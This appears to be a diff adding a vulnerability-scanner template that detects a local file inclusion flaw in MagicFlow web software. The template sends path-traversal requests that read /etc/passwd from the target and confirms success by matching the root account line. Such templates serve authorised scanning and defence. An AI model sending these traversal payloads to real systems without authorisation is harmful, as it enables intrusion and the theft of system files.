@@ -1,0 +1,23 @@
+id: magicflow-lfi
+info:
+  name: MagicFlow - Local File Inclusion
+  severity: high
+  tags:
+  - magicflow
+  - lfi
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/msa/main.xp?Fun=msaDataCenetrDownLoadMore+delflag=1+downLoadFileName=msagroup.txt+downLoadFile=../../../../../../etc/passwd'
+  - '{{BaseURL}}/msa/../../../../../../../../etc/passwd'
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - 'root:.*:0:0:'
+  - type: status
+    status:
+    - 200
